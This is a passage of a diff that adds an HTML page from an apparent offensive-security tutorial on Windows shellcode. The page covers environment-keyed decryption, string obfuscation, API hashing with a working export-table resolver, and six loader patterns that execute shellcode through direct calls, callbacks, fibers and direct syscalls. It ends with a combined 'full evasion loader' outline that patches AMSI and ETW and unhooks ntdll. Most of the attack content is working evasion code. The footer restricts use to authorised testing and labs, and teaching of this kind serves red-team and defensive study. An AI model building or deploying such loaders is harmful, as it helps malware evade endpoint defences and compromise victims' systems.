+<span class="kt">char</span><span class="w"> </span><span class="n">combined</span><span class="p">[</span><span class="mi">512</span><span class="p">];</span>
+<span class="n">sprintf</span><span class="p">(</span><span class="n">combined</span><span class="p">,</span><span class="w"> </span><span class="s">"%s_%s"</span><span class="p">,</span><span class="w"> </span><span class="n">hostname</span><span class="p">,</span><span class="w"> </span><span class="n">domain</span><span class="p">);</span>
+<span class="n">SHA256</span><span class="p">(</span><span class="n">combined</span><span class="p">,</span><span class="w"> </span><span class="n">strlen</span><span class="p">(</span><span class="n">combined</span><span class="p">),</span><span class="w"> </span><span class="n">key</span><span class="p">);</span>
+
+<span class="c1">// Decrypt shellcode with the derived key</span>
+<span class="n">aes_decrypt</span><span class="p">(</span><span class="n">encrypted_shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">,</span><span class="w"> </span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="n">iv</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">pt_len</span><span class="p">);</span>
+
+<span class="c1">// If wrong environment → wrong key → garbage → crash (not detection)</span>
+</code></pre></div>
+
+<p>Other keying sources:</p>
+<ul>
+<li><strong>Username</strong> - only works for a specific user</li>
+<li><strong>MAC address</strong> - only works on a specific machine</li>
+<li><strong>Process name</strong> - only works when injected into the right process</li>
+<li><strong>Time-based</strong> - only works within a time window</li>
+<li><strong>File existence</strong> - only works if a specific file exists (checks for target-specific software)</li>
+</ul>
+<h2 id="string-obfuscation">String Obfuscation</h2>
+<p>Strings like <code>"VirtualAlloc"</code>, <code>"ntdll.dll"</code>, <code>"AmsiScanBuffer"</code> in your binary are IOCs. Hide them:</p>
+<h3 id="stack-strings">Stack Strings</h3>
+<p>Build the string on the stack at runtime:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Instead of: char *s = "VirtualAlloc";</span>
+<span class="c1">// Build it character by character:</span>
+<span class="kt">char</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">13</span><span class="p">];</span>
+<span class="n">s</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="o">=</span><span class="sc">'V'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span><span class="o">=</span><span class="sc">'i'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">2</span><span class="p">]</span><span class="o">=</span><span class="sc">'r'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">3</span><span class="p">]</span><span class="o">=</span><span class="sc">'t'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">4</span><span class="p">]</span><span class="o">=</span><span class="sc">'u'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">5</span><span class="p">]</span><span class="o">=</span><span class="sc">'a'</span><span class="p">;</span>
+<span class="n">s</span><span class="p">[</span><span class="mi">6</span><span class="p">]</span><span class="o">=</span><span class="sc">'l'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">7</span><span class="p">]</span><span class="o">=</span><span class="sc">'A'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">8</span><span class="p">]</span><span class="o">=</span><span class="sc">'l'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">9</span><span class="p">]</span><span class="o">=</span><span class="sc">'l'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">10</span><span class="p">]</span><span class="o">=</span><span class="sc">'o'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">11</span><span class="p">]</span><span class="o">=</span><span class="sc">'c'</span><span class="p">;</span><span class="w"> </span><span class="n">s</span><span class="p">[</span><span class="mi">12</span><span class="p">]</span><span class="o">=</span><span class="mi">0</span><span class="p">;</span>
+
+<span class="c1">// Compiler may optimize this back to a string - use volatile or separate statements</span>
+</code></pre></div>
+
+<h3 id="compile-time-encryption">Compile-Time Encryption</h3>
+<div class="highlight"><pre><span></span><code><span class="c1">// C++ template metaprogramming to encrypt strings at compile time</span>
+<span class="c1">// Many open-source implementations exist (e.g., skCrypter, xorstr)</span>
+
+<span class="c1">// Usage:</span>
+<span class="k">auto</span><span class="w"> </span><span class="n">s</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">xorstr</span><span class="p">(</span><span class="s">"VirtualAlloc"</span><span class="p">);</span>
+<span class="c1">// The string "VirtualAlloc" never appears in the binary</span>
+<span class="c1">// It's XOR-encrypted at compile time and decrypted at runtime</span>
+</code></pre></div>
+
+<h3 id="api-hashing">API Hashing</h3>
+<p>Replace string lookups with hash comparisons:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// DJB2 hash</span>
+<span class="n">DWORD</span><span class="w"> </span><span class="nf">djb2</span><span class="p">(</span><span class="k">const</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">str</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">hash</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">5381</span><span class="p">;</span>
+<span class="w">    </span><span class="kt">int</span><span class="w"> </span><span class="n">c</span><span class="p">;</span>
+<span class="w">    </span><span class="k">while</span><span class="w"> </span><span class="p">((</span><span class="n">c</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="o">*</span><span class="n">str</span><span class="o">++</span><span class="p">))</span>
+<span class="w">        </span><span class="n">hash</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">((</span><span class="n">hash</span><span class="w"> </span><span class="o">&lt;&lt;</span><span class="w"> </span><span class="mi">5</span><span class="p">)</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">hash</span><span class="p">)</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">c</span><span class="p">;</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="n">hash</span><span class="p">;</span>
+<span class="p">}</span>
+
+<span class="c1">// Pre-computed at build time:</span>
+<span class="c1">// djb2("VirtualAlloc")     = 0x91AFCA54</span>
+<span class="c1">// djb2("GetProcAddress")   = 0x7802F749</span>
+<span class="c1">// djb2("LoadLibraryA")     = 0x726774C</span>
+
+<span class="c1">// At runtime - walk export table, hash each name, compare</span>
+<span class="n">FARPROC</span><span class="w"> </span><span class="nf">resolve_by_hash</span><span class="p">(</span><span class="n">HMODULE</span><span class="w"> </span><span class="n">mod</span><span class="p">,</span><span class="w"> </span><span class="n">DWORD</span><span class="w"> </span><span class="n">target_hash</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">PIMAGE_DOS_HEADER</span><span class="w"> </span><span class="n">dos</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_DOS_HEADER</span><span class="p">)</span><span class="n">mod</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PIMAGE_NT_HEADERS</span><span class="w"> </span><span class="n">nt</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_NT_HEADERS</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">dos</span><span class="o">-&gt;</span><span class="n">e_lfanew</span><span class="p">);</span>
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="n">exp_rva</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">nt</span><span class="o">-&gt;</span><span class="n">OptionalHeader</span><span class="p">.</span><span class="n">DataDirectory</span><span class="p">[</span><span class="mi">0</span><span class="p">].</span><span class="n">VirtualAddress</span><span class="p">;</span>
+<span class="w">    </span><span class="n">PIMAGE_EXPORT_DIRECTORY</span><span class="w"> </span><span class="n">exp</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">PIMAGE_EXPORT_DIRECTORY</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">exp_rva</span><span class="p">);</span>
+
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="o">*</span><span class="n">names</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">exp</span><span class="o">-&gt;</span><span class="n">AddressOfNames</span><span class="p">);</span>
+<span class="w">    </span><span class="n">WORD</span><span class="w"> </span><span class="o">*</span><span class="n">ordinals</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">WORD</span><span class="o">*</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">exp</span><span class="o">-&gt;</span><span class="n">AddressOfNameOrdinals</span><span class="p">);</span>
+<span class="w">    </span><span class="n">DWORD</span><span class="w"> </span><span class="o">*</span><span class="n">functions</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD</span><span class="o">*</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">exp</span><span class="o">-&gt;</span><span class="n">AddressOfFunctions</span><span class="p">);</span>
+
+<span class="w">    </span><span class="k">for</span><span class="w"> </span><span class="p">(</span><span class="n">DWORD</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="mi">0</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="w"> </span><span class="o">&lt;</span><span class="w"> </span><span class="n">exp</span><span class="o">-&gt;</span><span class="n">NumberOfNames</span><span class="p">;</span><span class="w"> </span><span class="n">i</span><span class="o">++</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">        </span><span class="kt">char</span><span class="w"> </span><span class="o">*</span><span class="n">name</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">(</span><span class="kt">char</span><span class="o">*</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">names</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
+<span class="w">        </span><span class="k">if</span><span class="w"> </span><span class="p">(</span><span class="n">djb2</span><span class="p">(</span><span class="n">name</span><span class="p">)</span><span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="n">target_hash</span><span class="p">)</span>
+<span class="w">            </span><span class="k">return</span><span class="w"> </span><span class="p">(</span><span class="n">FARPROC</span><span class="p">)((</span><span class="n">BYTE</span><span class="o">*</span><span class="p">)</span><span class="n">mod</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="n">functions</span><span class="p">[</span><span class="n">ordinals</span><span class="p">[</span><span class="n">i</span><span class="p">]]);</span>
+<span class="w">    </span><span class="p">}</span>
+<span class="w">    </span><span class="k">return</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div>
+
+<h2 id="loader-patterns">Loader Patterns</h2>
+<h3 id="pattern-1-basic-caught-immediately">Pattern 1: Basic (Caught Immediately)</h3>
+<div class="highlight"><pre><span></span><code><span class="c1">// VirtualAlloc + memcpy + direct call</span>
+<span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">mem</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAlloc</span><span class="p">(</span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">,</span><span class="w"> </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READWRITE</span><span class="p">);</span>
+<span class="n">memcpy</span><span class="p">(</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">);</span>
+<span class="p">((</span><span class="kt">void</span><span class="p">(</span><span class="o">*</span><span class="p">)())</span><span class="n">mem</span><span class="p">)();</span>
+</code></pre></div>
+
+<p>Problems: RWX memory, unencrypted shellcode on disk, direct call from unbacked memory.</p>
+<h3 id="pattern-2-encrypted-two-stage-permissions">Pattern 2: Encrypted + Two-Stage Permissions</h3>
+<div class="highlight"><pre><span></span><code><span class="c1">// Decrypt → allocate RW → copy → flip to RX → execute</span>
+<span class="kt">unsigned</span><span class="w"> </span><span class="kt">char</span><span class="w"> </span><span class="n">key</span><span class="p">[]</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="p">{</span><span class="w"> </span><span class="p">...</span><span class="w"> </span><span class="p">};</span>
+<span class="n">xor_decrypt</span><span class="p">(</span><span class="n">encrypted_sc</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">,</span><span class="w"> </span><span class="n">key</span><span class="p">,</span><span class="w"> </span><span class="k">sizeof</span><span class="p">(</span><span class="n">key</span><span class="p">));</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">mem</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">VirtualAlloc</span><span class="p">(</span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">,</span><span class="w"> </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+<span class="n">memcpy</span><span class="p">(</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="n">encrypted_sc</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">);</span>
+
+<span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="n">VirtualProtect</span><span class="p">(</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="p">((</span><span class="kt">void</span><span class="p">(</span><span class="o">*</span><span class="p">)())</span><span class="n">mem</span><span class="p">)();</span>
+</code></pre></div>
+
+<p>Better: no RWX allocation, encrypted on disk. Still: direct call from unbacked memory, VirtualProtect RW→RX transition logged.</p>
+<h3 id="pattern-3-callback-execution">Pattern 3: Callback Execution</h3>
+<p>Instead of calling the shellcode directly (which is suspicious), use a Windows API that accepts a callback:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// These APIs call a function pointer you provide - your shellcode</span>
+
+<span class="c1">// EnumDesktopsA</span>
+<span class="n">EnumDesktopsA</span><span class="p">(</span><span class="n">GetProcessWindowStation</span><span class="p">(),</span><span class="w"> </span><span class="p">(</span><span class="n">DESKTOPENUMPROCA</span><span class="p">)</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// EnumWindows</span>
+<span class="n">EnumWindows</span><span class="p">((</span><span class="n">WNDENUMPROC</span><span class="p">)</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// EnumChildWindows</span>
+<span class="n">EnumChildWindows</span><span class="p">(</span><span class="n">GetDesktopWindow</span><span class="p">(),</span><span class="w"> </span><span class="p">(</span><span class="n">WNDENUMPROC</span><span class="p">)</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// CreateTimerQueueTimer</span>
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hTimer</span><span class="p">,</span><span class="w"> </span><span class="n">hQueue</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateTimerQueue</span><span class="p">();</span>
+<span class="n">CreateTimerQueueTimer</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hTimer</span><span class="p">,</span><span class="w"> </span><span class="n">hQueue</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="n">WAITORTIMERCALLBACK</span><span class="p">)</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+
+<span class="c1">// CertEnumSystemStore</span>
+<span class="n">CertEnumSystemStore</span><span class="p">(</span><span class="n">CERT_SYSTEM_STORE_CURRENT_USER</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="n">PFN_CERT_ENUM_SYSTEM_STORE</span><span class="p">)</span><span class="n">mem</span><span class="p">);</span>
+
+<span class="c1">// EnumResourceTypesA</span>
+<span class="n">EnumResourceTypesA</span><span class="p">(</span><span class="n">GetModuleHandle</span><span class="p">(</span><span class="nb">NULL</span><span class="p">),</span><span class="w"> </span><span class="p">(</span><span class="n">ENUMRESTYPEPROCA</span><span class="p">)</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">);</span>
+</code></pre></div>
+
+<p>The call stack shows the callback was invoked by a legitimate Windows API - harder to flag than a direct call.</p>
+<h3 id="pattern-4-fiber-execution">Pattern 4: Fiber Execution</h3>
+<p>Convert the current thread to a fiber, create a new fiber pointing to shellcode, switch to it:</p>
+<div class="highlight"><pre><span></span><code><span class="n">ConvertThreadToFiber</span><span class="p">(</span><span class="nb">NULL</span><span class="p">);</span>
+<span class="kt">void</span><span class="w"> </span><span class="o">*</span><span class="n">fiber</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">CreateFiber</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="p">(</span><span class="n">LPFIBER_START_ROUTINE</span><span class="p">)</span><span class="n">mem</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">SwitchToFiber</span><span class="p">(</span><span class="n">fiber</span><span class="p">);</span>
+</code></pre></div>
+
+<h3 id="pattern-5-syscall-based-loader">Pattern 5: Syscall-Based Loader</h3>
+<p>Replace all API calls with direct or indirect syscalls to bypass user-mode hooks:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// Instead of VirtualAlloc → NtAllocateVirtualMemory via syscall</span>
+<span class="c1">// Instead of VirtualProtect → NtProtectVirtualMemory via syscall</span>
+<span class="c1">// Instead of CreateThread → NtCreateThreadEx via syscall</span>
+
+<span class="n">PVOID</span><span class="w"> </span><span class="n">base</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="nb">NULL</span><span class="p">;</span>
+<span class="n">SIZE_T</span><span class="w"> </span><span class="n">size</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="n">sc_len</span><span class="p">;</span>
+<span class="n">NtAllocateVirtualMemory_Syscall</span><span class="p">(</span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">base</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">size</span><span class="p">,</span>
+<span class="w">                                 </span><span class="n">MEM_COMMIT</span><span class="w"> </span><span class="o">|</span><span class="w"> </span><span class="n">MEM_RESERVE</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_READWRITE</span><span class="p">);</span>
+<span class="n">memcpy</span><span class="p">(</span><span class="n">base</span><span class="p">,</span><span class="w"> </span><span class="n">shellcode</span><span class="p">,</span><span class="w"> </span><span class="n">sc_len</span><span class="p">);</span>
+
+<span class="n">DWORD</span><span class="w"> </span><span class="n">old</span><span class="p">;</span>
+<span class="n">NtProtectVirtualMemory_Syscall</span><span class="p">(</span><span class="n">GetCurrentProcess</span><span class="p">(),</span><span class="w"> </span><span class="o">&amp;</span><span class="n">base</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">size</span><span class="p">,</span><span class="w"> </span><span class="n">PAGE_EXECUTE_READ</span><span class="p">,</span><span class="w"> </span><span class="o">&amp;</span><span class="n">old</span><span class="p">);</span>
+
+<span class="n">HANDLE</span><span class="w"> </span><span class="n">hThread</span><span class="p">;</span>
+<span class="n">NtCreateThreadEx_Syscall</span><span class="p">(</span><span class="o">&amp;</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="n">THREAD_ALL_ACCESS</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">GetCurrentProcess</span><span class="p">(),</span>
+<span class="w">                          </span><span class="n">base</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">,</span><span class="w"> </span><span class="n">FALSE</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="mi">0</span><span class="p">,</span><span class="w"> </span><span class="nb">NULL</span><span class="p">);</span>
+<span class="n">WaitForSingleObject</span><span class="p">(</span><span class="n">hThread</span><span class="p">,</span><span class="w"> </span><span class="n">INFINITE</span><span class="p">);</span>
+</code></pre></div>
+
+<h3 id="pattern-6-full-evasion-loader">Pattern 6: Full Evasion Loader</h3>
+<p>Combines multiple techniques:</p>
+<div class="highlight"><pre><span></span><code><span class="c1">// 1. Decrypt shellcode (AES, key derived from environment)</span>
+<span class="c1">// 2. Unhook ntdll.dll (restore clean copy)</span>
+<span class="c1">// 3. Bypass AMSI (patch AmsiScanBuffer)</span>
+<span class="c1">// 4. Bypass ETW (patch EtwEventWrite)</span>
+<span class="c1">// 5. Allocate memory via indirect syscall (NtAllocateVirtualMemory)</span>
+<span class="c1">// 6. Write shellcode</span>
+<span class="c1">// 7. Change permissions via indirect syscall (NtProtectVirtualMemory)</span>
+<span class="c1">// 8. Execute via callback with spoofed call stack</span>
+<span class="c1">// 9. Sleep obfuscation between beacon callbacks</span>
+</code></pre></div>
+
+<p>Each layer addresses a specific detection:</p>
+<ul>
+<li>Encryption → static scanning</li>
+<li>Unhooking → user-mode hooks</li>
+<li>AMSI/ETW bypass → script/telemetry monitoring</li>
+<li>Indirect syscalls → hook bypass with clean call stack</li>
+<li>Callback execution → suspicious thread creation</li>
+<li>Sleep obfuscation → memory scanning during sleep</li>
+</ul>
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>Shellcode is raw PIC machine code - no PE structure, resolves dependencies at runtime</li>
+<li>PIC requires RIP-relative addressing, no globals, no imports, and runtime API resolution via PEB walking</li>
+<li>Staged shellcode downloads the beacon at runtime (small but noisy); stageless embeds it (large but self-contained)</li>
+<li>Encryption (XOR/AES/RC4) defeats static signature matching - environmental keying defeats sandbox analysis</li>
+<li>API hashing hides function names from static analysis - the hash replaces the string</li>
+<li>Loaders progress from basic (VirtualAlloc + call) to advanced (syscalls + unhooking + callback + sleep obfuscation)</li>
+<li>Callback execution through legitimate Windows APIs creates cleaner call stacks than direct function pointer calls</li>
+<li>A production loader combines all layers because each one counters a different detection mechanism</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="10-amsi.html"><span class="dir">&#8592; Previous</span><span class="ttl">AMSI &amp; Script-Level Defenses</span></a><a class="next" href="12-process-injection.html"><span class="dir">Next &#8594;</span><span class="ttl">Process Injection</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#what-is-shellcode" class="h2">What Is Shellcode?</a>
+<a href="#position-independent-code-pic" class="h2">Position-Independent Code (PIC)</a>
+<a href="#rules-for-writing-pic" class="h3">Rules for Writing PIC</a>
+<a href="#shellcode-generation" class="h2">Shellcode Generation</a>
+<a href="#msfvenom-metasploit" class="h3">msfvenom (Metasploit)</a>
+<a href="#cobalt-strike" class="h3">Cobalt Strike</a>
+<a href="#donut" class="h3">Donut</a>
+<a href="#custom-shellcode" class="h3">Custom Shellcode</a>
+<a href="#staged-vs-stageless" class="h2">Staged vs Stageless</a>
+<a href="#staged" class="h3">Staged</a>
+<a href="#stageless" class="h3">Stageless</a>
+<a href="#shellcode-encryption" class="h2">Shellcode Encryption</a>
+<a href="#xor-encryption" class="h3">XOR Encryption</a>
+<a href="#aes-encryption" class="h3">AES Encryption</a>
+<a href="#rc4-encryption" class="h3">RC4 Encryption</a>
+<a href="#environmental-keying" class="h2">Environmental Keying</a>
+<a href="#string-obfuscation" class="h2">String Obfuscation</a>
+<a href="#stack-strings" class="h3">Stack Strings</a>
+<a href="#compile-time-encryption" class="h3">Compile-Time Encryption</a>
+<a href="#api-hashing" class="h3">API Hashing</a>
+<a href="#loader-patterns" class="h2">Loader Patterns</a>
+<a href="#pattern-1-basic-caught-immediately" class="h3">Pattern 1: Basic (Caught Immediately)</a>
+<a href="#pattern-2-encrypted-two-stage-permissions" class="h3">Pattern 2: Encrypted + Two-Stage Permissions</a>
+<a href="#pattern-3-callback-execution" class="h3">Pattern 3: Callback Execution</a>
+<a href="#pattern-4-fiber-execution" class="h3">Pattern 4: Fiber Execution</a>
+<a href="#pattern-5-syscall-based-loader" class="h3">Pattern 5: Syscall-Based Loader</a>
+<a href="#pattern-6-full-evasion-loader" class="h3">Pattern 6: Full Evasion Loader</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
